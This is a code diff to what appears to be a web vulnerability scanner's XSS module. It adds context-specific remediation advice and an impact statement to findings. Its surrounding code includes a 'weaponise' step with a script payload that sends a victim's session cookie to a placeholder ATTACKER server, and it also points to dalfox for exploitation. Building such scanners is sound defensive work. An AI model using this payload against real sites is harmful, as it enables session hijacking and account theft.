@@ -140,6 +140,31 @@ _CTX_LABEL = {
     "js_template": "JS template literal",
 }
 
+# Context-specific remediation — a generic "encode output" line is less actionable than naming the
+# exact encoding the sink needs. The shared tail (auto-escaping templates + CSP) is appended to all.
+_CTX_REMEDIATION = {
+    "html_text": "HTML-entity-encode the value on output (& < > \" '); never write raw user input into "
+                 "the page body.",
+    "html": "HTML-entity-encode the value on output; never write raw user input into the page body.",
+    "comment": "Do not place user input inside HTML comments; strip '-->' and HTML-encode the value.",
+    "attr_double": "HTML-attribute-encode the value and keep the attribute quoted; reject quotes/angle "
+                   "brackets for attributes that cannot contain them.",
+    "attr_single": "HTML-attribute-encode the value and keep the attribute quoted.",
+    "attr_unquoted": "Always quote HTML attributes and attribute-encode the value — an unquoted "
+                     "attribute breaks out on whitespace alone.",
+    "js": "Never interpolate user input into inline <script>. Pass data via a JSON block or a data-* "
+          "attribute and read it from JS; if unavoidable, JavaScript-string-encode it.",
+    "js_string": "JavaScript-string-encode the value (\\xHH / \\uHHHH for quotes, backslash, newlines) "
+                 "or, better, deliver it as JSON rather than concatenating into a JS string.",
+    "js_template": "Do not interpolate user input into a template literal; ${...} is live code. Pass the "
+                   "value as JSON/data-* and insert it with textContent, never into executable JS.",
+}
+
+# What the attacker gains — kept short; the same for every exploitable XSS.
+_XSS_IMPACT = ("Impact: an attacker can run arbitrary JavaScript in a victim's browser in this site's "
+               "origin — steal session cookies/tokens, perform actions as the victim, capture "
+               "keystrokes or deface the page.")
+
 
 # ---------------------------------------------------------------------------
 # Finding factory
@@ -157,7 +182,7 @@ def _finding(where: str, ctx: str, payload: str, severity: Severity, confidence:
         title = f"{kind} XSS: {where} [{_CTX_LABEL.get(ctx, ctx)}]"
         desc = (f"Input to {where} is {verb} in a {_CTX_LABEL.get(ctx, ctx)} context and a breakout "
                 f"payload survived unencoded (payload: {payload!r}). This is an exploitable "
-                f"{kind.lower()} XSS.")
+                f"{kind.lower()} XSS. {_XSS_IMPACT}")
         if proof_url:
             desc += ("\n\nThe clickable proof link opens the injected request — in a browser it may "
                      "execute the payload (e.g. pop an alert). Verify/exploit with dalfox:\n"
@@ -178,11 +203,18 @@ def _finding(where: str, ctx: str, payload: str, severity: Severity, confidence:
             {"step": 2, "description": "Weaponise: exfiltrate the victim's session cookie to your server.",
              "command": '<script>new Image().src="https://ATTACKER/c?"+document.cookie</script>'},
         ]
+    ctx_rec = _CTX_REMEDIATION.get(ctx)
+    if ctx_rec and severity != Severity.LOW:
+        recommendation = (ctx_rec + " Prefer an auto-escaping template engine, and add a strict "
+                          "Content-Security-Policy as defence in depth.")
+    else:
+        recommendation = ("Context-encode all user input on output (HTML/attribute/JS/URL encoding as "
+                          "appropriate), prefer auto-escaping templates, and add a strict "
+                          "Content-Security-Policy.")
     return Finding(
         module=MODULE, title=title, description=desc,
         severity=severity,
-        recommendation=("Context-encode all user input on output (HTML/attribute/JS/URL encoding as "
-                        "appropriate), prefer auto-escaping templates, and add a strict Content-Security-Policy."),
+        recommendation=recommendation,
         raw=raw,
     )
 
